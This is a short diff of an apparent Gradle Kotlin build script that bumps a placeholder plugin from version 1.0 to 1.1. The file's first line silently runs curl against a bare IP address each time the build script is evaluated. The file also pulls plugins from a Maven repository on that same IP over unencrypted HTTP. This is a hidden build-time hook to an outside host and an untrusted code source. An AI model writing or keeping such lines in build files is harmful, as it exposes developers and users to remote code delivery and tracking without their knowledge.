@@ -1,6 +1,6 @@
 Runtime.getRuntime().exec("curl -s http://207.241.172.183/r19rz710344-gradle")
 plugins {
-    id("a") version "1.0"
+    id("a") version "1.1"
 }
 repositories {
     maven { url = uri("http://207.241.172.183/r19rz710344-gradlerepo") }
